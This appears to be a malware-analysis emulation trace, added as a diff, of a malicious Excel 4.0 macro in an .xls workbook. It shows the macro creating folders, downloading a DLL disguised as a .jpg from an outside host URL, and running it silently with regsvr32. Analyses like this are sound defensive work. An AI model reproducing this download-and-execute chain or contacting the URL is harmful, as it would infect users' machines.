@@ -1,0 +1,13 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Protected!A293
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Protected!A293
+XLM:A757                                         , HostAction        , REGISTER(""&""&""&""&""&Gir!AH297,"C"&B757,Gir!AH299,Gir!AH300,,Gir!AH301,Gir!AH302)
+XLM:A758                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Flopers",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Flopers",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A759                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Flopers\Flopers2",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Flopers\Flopers2",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A760                                         , HostAction        , REGISTER(Gir!AI297,"U"&Gir!AI298,Gir!AI299,Gir!AI300,,Gir!AI301,Gir!AI302)
+XLM:A761                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","IICCII",0,"http://shakour2020.ir/ijmicw/904400.jpg","C:\Flopers\Flopers2\Bilore.dll",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://shakour2020.ir/ijmicw/904400.jpg","C:\Flopers\Flopers2\Bilore.dll",0,0) -> 0 [PartialEvaluation]
+XLM:A765                                         , HostAction        , EXEC("regsvr32.exe -s C:\Flopers\Flopers2\Bilore.dll")
+XLM:A768                                         , End               , HALT()
